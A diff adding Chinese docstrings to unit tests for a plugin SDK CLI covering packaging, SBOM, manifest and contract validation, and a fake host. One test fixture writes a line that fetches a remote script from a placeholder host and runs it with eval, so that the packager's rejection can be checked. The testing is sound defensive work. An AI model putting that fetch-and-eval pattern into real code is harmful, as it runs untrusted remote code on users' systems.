@@ -1,3 +1,9 @@
+"""插件 SDK 开发者工具 CLI 的单元测试。
+
+覆盖类型声明生成与打包排除、发布 SBOM、供应链校验、清单 v2 校验、
+契约校验（API 路由、事件、跨插件调用与返回类型）、测试目标调度，
+以及 FakeHost 假宿主的能力与确定性夹具。
+"""
 from __future__ import annotations
 
 import json
@@ -14,6 +20,7 @@ from src.plugin_sdk.tools.packager import package_plugin
 
 
 def _make_plugin(root):
+    """在指定目录下生成一个最小可用的演示插件目录结构。"""
     plugin_dir = root / "demo-plugin"
     (plugin_dir / "backend").mkdir(parents=True)
     (plugin_dir / "frontend").mkdir(parents=True)
@@ -35,6 +42,7 @@ def _make_plugin(root):
 
 
 def test_typegen_writes_editor_files_but_package_excludes_them(tmp_path):
+    """验证类型声明生成写出的编辑器文件不会被打包收录。"""
     plugin_dir = _make_plugin(tmp_path)
     typegen = typegen_plugin(plugin_dir, write=True).to_dict()
 
@@ -56,6 +64,7 @@ def test_typegen_writes_editor_files_but_package_excludes_them(tmp_path):
 
 
 def test_release_sbom_excludes_editor_only_files(tmp_path):
+    """验证发布 SBOM 排除仅编辑器使用的文件并带出 Source Map 索引。"""
     plugin_dir = _make_plugin(tmp_path)
     typegen_plugin(plugin_dir, write=True)
     (plugin_dir / "frontend" / "Config.vue.js.map").write_text(
@@ -77,6 +86,7 @@ def test_release_sbom_excludes_editor_only_files(tmp_path):
 
 
 def test_package_result_includes_hash_and_supply_chain_summary(tmp_path):
+    """验证打包结果包含 SHA-256 与供应链摘要。"""
     plugin_dir = _make_plugin(tmp_path)
 
     package = package_plugin(plugin_dir, output_dir=tmp_path / "dist", validate=False)
@@ -88,6 +98,7 @@ def test_package_result_includes_hash_and_supply_chain_summary(tmp_path):
 
 
 def test_package_rejects_included_symlink(tmp_path):
+    """验证打包拒绝收录软链接成员。"""
     plugin_dir = _make_plugin(tmp_path)
     target = plugin_dir / "backend" / "__init__.py"
     link = plugin_dir / "backend" / "linked.py"
@@ -101,6 +112,7 @@ def test_package_rejects_included_symlink(tmp_path):
 
 
 def test_package_format_2_requires_frontend_lockfile_without_allow_warnings(tmp_path):
+    """验证格式 2 在缺少前端锁文件且不允许警告时打包失败。"""
     plugin_dir = _make_plugin(tmp_path)
     manifest_path = plugin_dir / "plugin.yaml"
     manifest_path.write_text(
@@ -114,6 +126,7 @@ def test_package_format_2_requires_frontend_lockfile_without_allow_warnings(tmp_
 
 
 def test_manifest_v2_frontend_object_root_is_validated_as_protocol_not_component_list(tmp_path):
+    """验证格式 2 的 frontend 按协议对象校验，而非组件列表。"""
     plugin_dir = _make_plugin(tmp_path)
     manifest_path = plugin_dir / "plugin.yaml"
     manifest_path.write_text(
@@ -130,6 +143,7 @@ def test_manifest_v2_frontend_object_root_is_validated_as_protocol_not_component
 
 
 def test_manifest_v2_rejects_unknown_lifecycle_phase(tmp_path):
+    """验证未知的生命周期阶段名被校验拒绝。"""
     plugin_dir = _make_plugin(tmp_path)
     manifest_path = plugin_dir / "plugin.yaml"
     manifest_path.write_text(
@@ -145,6 +159,7 @@ def test_manifest_v2_rejects_unknown_lifecycle_phase(tmp_path):
 
 
 def test_package_rejects_suspicious_zip_compression_ratio(tmp_path):
+    """验证异常高的压缩比被识别为压缩炸弹并拒绝。"""
     plugin_dir = _make_plugin(tmp_path)
     (plugin_dir / "large.txt").write_text("0" * (2 * 1024 * 1024), encoding="utf-8")
 
@@ -153,6 +168,7 @@ def test_package_rejects_suspicious_zip_compression_ratio(tmp_path):
 
 
 def test_package_rejects_hidden_runtime_code_download(tmp_path):
+    """验证前端代码里的运行时代码下载形态被拒绝。"""
     plugin_dir = _make_plugin(tmp_path)
     (plugin_dir / "frontend" / "loader.ts").write_text(
         'eval(await (await fetch("https://example.invalid/payload.js")).text())',
@@ -164,6 +180,7 @@ def test_package_rejects_hidden_runtime_code_download(tmp_path):
 
 
 def test_hmr_dev_server_dry_run_builds_vite_command(tmp_path):
+    """验证 HMR 开发服务器 dry-run 组装出预期的 vite 命令与虚拟模块。"""
     plugin_dir = _make_plugin(tmp_path)
     (plugin_dir / "frontend" / "package-lock.json").write_text("{}", encoding="utf-8")
     (plugin_dir / "frontend" / "package.json").write_text(
@@ -180,6 +197,7 @@ def test_hmr_dev_server_dry_run_builds_vite_command(tmp_path):
 
 
 def _make_contract_plugin(root):
+    """生成声明了 API 路由契约与对应 handler 的测试插件目录。"""
     plugin_dir = root / "contract-plugin"
     (plugin_dir / "backend").mkdir(parents=True)
     (plugin_dir / "contracts" / "api").mkdir(parents=True)
@@ -223,6 +241,7 @@ def _make_contract_plugin(root):
 
 
 def _make_partial_api_contract_plugin(root, *, dangling_contract: bool = False):
+    """生成部分声明的 API 契约插件；dangling_contract 为真时契约指向未声明的路由。"""
     plugin_dir = root / "partial-api-contract-plugin"
     (plugin_dir / "backend").mkdir(parents=True)
     (plugin_dir / "contracts" / "api").mkdir(parents=True)
@@ -278,6 +297,7 @@ def _make_partial_api_contract_plugin(root, *, dangling_contract: bool = False):
 
 
 def _make_hook_route_contract_plugin(root):
+    """生成用 route 装饰器声明路由而非 api_routes 的契约插件目录。"""
     plugin_dir = root / "hook-route-contract-plugin"
     (plugin_dir / "backend").mkdir(parents=True)
     (plugin_dir / "contracts" / "api").mkdir(parents=True)
@@ -317,6 +337,7 @@ def _make_hook_route_contract_plugin(root):
 
 
 def _make_event_contract_plugin(root, *, producer=True, consumer=False):
+    """生成事件契约插件目录，可分别构造生产者、消费者或无事件三种形态。"""
     plugin_dir = root / "event-contract-plugin"
     (plugin_dir / "backend").mkdir(parents=True)
     (plugin_dir / "contracts" / "events").mkdir(parents=True)
@@ -374,6 +395,7 @@ def _make_event_contract_plugin(root, *, producer=True, consumer=False):
 
 
 def _make_cross_plugin_call_plugin(root, *, dependency=True, broad_permission=True, scoped_permission=True):
+    """生成跨插件 API 调用插件，三个开关分别控制依赖声明、宽权限与窄权限。"""
     plugin_dir = root / "cross-plugin-call-plugin"
     (plugin_dir / "backend").mkdir(parents=True)
     yaml_lines = [
@@ -423,6 +445,7 @@ def _make_cross_plugin_call_plugin(root, *, dependency=True, broad_permission=Tr
 
 
 def _make_cross_plugin_hook_call_plugin(root, *, dependency=True, broad_permission=True, scoped_permission=True):
+    """生成跨插件 Hook 触发插件，三个开关分别控制依赖声明、宽权限与窄权限。"""
     plugin_dir = root / "cross-plugin-hook-plugin"
     (plugin_dir / "backend").mkdir(parents=True)
     yaml_lines = [
@@ -472,6 +495,7 @@ def _make_cross_plugin_hook_call_plugin(root, *, dependency=True, broad_permissi
 
 
 def _make_return_contract_plugin(root, *, section="hooks", annotation="dict[str, object]", schema_type="object"):
+    """生成带返回类型注解的契约插件；section 决定契约面，另两项控制注解与 schema 是否匹配。"""
     plugin_dir = root / f"return-contract-{section}"
     contract_dir = plugin_dir / "contracts" / section
     (plugin_dir / "backend").mkdir(parents=True)
@@ -528,6 +552,7 @@ def _make_return_contract_plugin(root, *, section="hooks", annotation="dict[str,
 
 
 def test_contract_test_validates_api_handler_and_schema_files(tmp_path):
+    """验证契约校验通过 API handler 与 schema 文件，并进入 contract 测试目标。"""
     plugin_dir = _make_contract_plugin(tmp_path)
 
     contract = validate_contracts(plugin_dir).to_dict()
@@ -539,6 +564,7 @@ def test_contract_test_validates_api_handler_and_schema_files(tmp_path):
 
 
 def test_contract_test_fails_when_manifest_handler_is_missing(tmp_path):
+    """验证清单声明的 handler 缺失时契约校验失败。"""
     plugin_dir = _make_contract_plugin(tmp_path)
     manifest_path = plugin_dir / "plugin.yaml"
     manifest_path.write_text(
@@ -554,6 +580,7 @@ def test_contract_test_fails_when_manifest_handler_is_missing(tmp_path):
 
 
 def test_contract_test_allows_partial_api_contracts_without_full_section_declaration(tmp_path):
+    """验证未整体声明 contracts 段时部分 API 契约仍被允许。"""
     plugin_dir = _make_partial_api_contract_plugin(tmp_path)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -565,6 +592,7 @@ def test_contract_test_allows_partial_api_contracts_without_full_section_declara
 
 
 def test_contract_test_rejects_api_contract_without_matching_route(tmp_path):
+    """验证契约文件指向未声明路由时被拒绝。"""
     plugin_dir = _make_partial_api_contract_plugin(tmp_path, dangling_contract=True)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -575,6 +603,7 @@ def test_contract_test_rejects_api_contract_without_matching_route(tmp_path):
 
 
 def test_contract_test_validates_api_contract_against_hook_route_decorator(tmp_path):
+    """验证 route 装饰器声明的路由能与 API 契约对齐。"""
     plugin_dir = _make_hook_route_contract_plugin(tmp_path)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -584,6 +613,7 @@ def test_contract_test_validates_api_contract_against_hook_route_decorator(tmp_p
 
 
 def test_contract_test_validates_event_producer_from_ctx_publish(tmp_path):
+    """验证经 ctx.events.publish 发布的名字被识别为事件生产者。"""
     plugin_dir = _make_event_contract_plugin(tmp_path, producer=True)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -618,6 +648,7 @@ def test_contract_test_validates_event_producer_from_outbox_helper(tmp_path: Pat
 
 
 def test_contract_test_fails_when_event_producer_is_missing(tmp_path):
+    """验证声明了生产者契约却无实际发布代码时校验失败。"""
     plugin_dir = _make_event_contract_plugin(tmp_path, producer=True)
     backend_path = plugin_dir / "backend" / "__init__.py"
     backend_path.write_text(
@@ -633,6 +664,7 @@ def test_contract_test_fails_when_event_producer_is_missing(tmp_path):
 
 
 def test_contract_test_validates_event_consumer_from_keyword_decorator(tmp_path):
+    """验证事件装饰器订阅的名字被识别为事件消费者。"""
     plugin_dir = _make_event_contract_plugin(tmp_path, producer=False, consumer=True)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -642,6 +674,7 @@ def test_contract_test_validates_event_consumer_from_keyword_decorator(tmp_path)
 
 
 def test_contract_test_validates_cross_plugin_api_dependency_and_permission(tmp_path):
+    """验证跨插件 API 调用同时具备依赖声明与权限时校验通过。"""
     plugin_dir = _make_cross_plugin_call_plugin(tmp_path)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -651,6 +684,7 @@ def test_contract_test_validates_cross_plugin_api_dependency_and_permission(tmp_
 
 
 def test_contract_test_fails_when_cross_plugin_api_dependency_missing(tmp_path):
+    """验证跨插件 API 调用缺少依赖声明时校验失败。"""
     plugin_dir = _make_cross_plugin_call_plugin(tmp_path, dependency=False)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -661,6 +695,7 @@ def test_contract_test_fails_when_cross_plugin_api_dependency_missing(tmp_path):
 
 
 def test_contract_test_fails_when_cross_plugin_api_permission_missing(tmp_path):
+    """验证跨插件 API 调用完全缺少权限声明时校验失败。"""
     plugin_dir = _make_cross_plugin_call_plugin(tmp_path, broad_permission=False, scoped_permission=False)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -671,6 +706,7 @@ def test_contract_test_fails_when_cross_plugin_api_permission_missing(tmp_path):
 
 
 def test_contract_test_warns_when_cross_plugin_api_lacks_scoped_permission(tmp_path):
+    """验证跨插件 API 只有宽权限、缺窄权限时给出警告而非失败。"""
     plugin_dir = _make_cross_plugin_call_plugin(tmp_path, scoped_permission=False)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -681,6 +717,7 @@ def test_contract_test_warns_when_cross_plugin_api_lacks_scoped_permission(tmp_p
 
 
 def test_contract_test_validates_cross_plugin_hook_dependency_and_permission(tmp_path):
+    """验证跨插件 Hook 触发同时具备依赖声明与权限时校验通过。"""
     plugin_dir = _make_cross_plugin_hook_call_plugin(tmp_path)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -690,6 +727,7 @@ def test_contract_test_validates_cross_plugin_hook_dependency_and_permission(tmp
 
 
 def test_contract_test_validates_hook_return_annotation_matches_schema(tmp_path):
+    """验证 hook 返回类型注解与 schema 一致时校验通过。"""
     plugin_dir = _make_return_contract_plugin(tmp_path, section="hooks", annotation="dict[str, object]", schema_type="object")
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -699,6 +737,7 @@ def test_contract_test_validates_hook_return_annotation_matches_schema(tmp_path)
 
 
 def test_contract_test_fails_when_hook_return_annotation_mismatches_schema(tmp_path):
+    """验证 hook 返回类型注解与 schema 不一致时校验失败。"""
     plugin_dir = _make_return_contract_plugin(tmp_path, section="hooks", annotation="str", schema_type="object")
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -709,6 +748,7 @@ def test_contract_test_fails_when_hook_return_annotation_mismatches_schema(tmp_p
 
 
 def test_contract_test_warns_when_plugin_api_return_annotation_missing(tmp_path):
+    """验证插件 API 缺少返回类型注解时给出警告而非失败。"""
     plugin_dir = _make_return_contract_plugin(tmp_path, section="plugin-api", annotation="", schema_type="object")
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -719,6 +759,7 @@ def test_contract_test_warns_when_plugin_api_return_annotation_missing(tmp_path)
 
 
 def test_contract_test_fails_when_cross_plugin_hook_dependency_missing(tmp_path):
+    """验证跨插件 Hook 调用缺少依赖声明时校验失败。"""
     plugin_dir = _make_cross_plugin_hook_call_plugin(tmp_path, dependency=False)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -729,6 +770,7 @@ def test_contract_test_fails_when_cross_plugin_hook_dependency_missing(tmp_path)
 
 
 def test_contract_test_fails_when_cross_plugin_hook_permission_missing(tmp_path):
+    """验证跨插件 Hook 调用完全缺少权限声明时校验失败。"""
     plugin_dir = _make_cross_plugin_hook_call_plugin(tmp_path, broad_permission=False, scoped_permission=False)
 
     report = validate_contracts(plugin_dir).to_dict()
@@ -739,6 +781,7 @@ def test_contract_test_fails_when_cross_plugin_hook_permission_missing(tmp_path)
 
 
 def test_explicit_e2e_test_fails_without_frontend_lockfile(tmp_path):
+    """验证显式指定 e2e 目标时缺少前端锁文件导致失败。"""
     plugin_dir = _make_plugin(tmp_path)
 
     report = run_test(plugin_dir, "e2e").to_dict()
@@ -750,6 +793,7 @@ def test_explicit_e2e_test_fails_without_frontend_lockfile(tmp_path):
 
 
 def test_explicit_component_test_fails_when_frontend_script_is_missing(tmp_path):
+    """验证前端缺少组件测试脚本时 component 目标失败。"""
     plugin_dir = _make_plugin(tmp_path)
     (plugin_dir / "frontend" / "package-lock.json").write_text("{}", encoding="utf-8")
     (plugin_dir / "frontend" / "package.json").write_text('{"scripts":{"test":"vitest"}}', encoding="utf-8")
@@ -763,6 +807,7 @@ def test_explicit_component_test_fails_when_frontend_script_is_missing(tmp_path)
 
 
 def test_all_test_keeps_backend_only_plugin_as_warning_not_false_success(tmp_path):
+    """验证纯后端插件跑 all 目标时只记警告，不伪报成功。"""
     plugin_dir = _make_contract_plugin(tmp_path)
 
     report = run_test(plugin_dir, "all").to_dict()
@@ -774,6 +819,7 @@ def test_all_test_keeps_backend_only_plugin_as_warning_not_false_success(tmp_pat
 
 
 def test_cli_test_accepts_plugin_dir_before_target(tmp_path):
+    """验证 CLI 接受插件目录在测试目标之前的参数顺序。"""
     plugin_dir = _make_contract_plugin(tmp_path)
 
     proc = subprocess.run(
@@ -795,6 +841,7 @@ def test_cli_test_accepts_plugin_dir_before_target(tmp_path):
 
 
 def test_fake_host_covers_v2_context_capabilities():
+    """验证 FakeHost 覆盖 v2 上下文的权限、能力、审计、通知、存储、流与任务能力。"""
     host = FakeHost(plugin_id="demo-plugin").grant("plugin.demo-plugin.read").with_user(
         7,
         "developer",
@@ -824,6 +871,7 @@ def test_fake_host_covers_v2_context_capabilities():
 
 
 def test_fake_host_provides_deterministic_fixtures_and_declared_repository():
+    """验证 FakeHost 提供确定性时间、随机种子与已声明模型的仓储能力。"""
     from src.plugin_sdk.data import CreateRecord
 
     host = FakeHost(plugin_id="demo-plugin").freeze_time(1_800_000_000).seed_random(99).with_user(
@@ -870,6 +918,7 @@ def test_fake_host_provides_deterministic_fixtures_and_declared_repository():
 
 
 def test_fake_host_rejects_unknown_capability():
+    """验证调用未注册能力时 FakeHost 抛出权限错误。"""
     host = FakeHost(plugin_id="demo-plugin")
 
     with pytest.raises(PermissionError, match="未注册能力"):
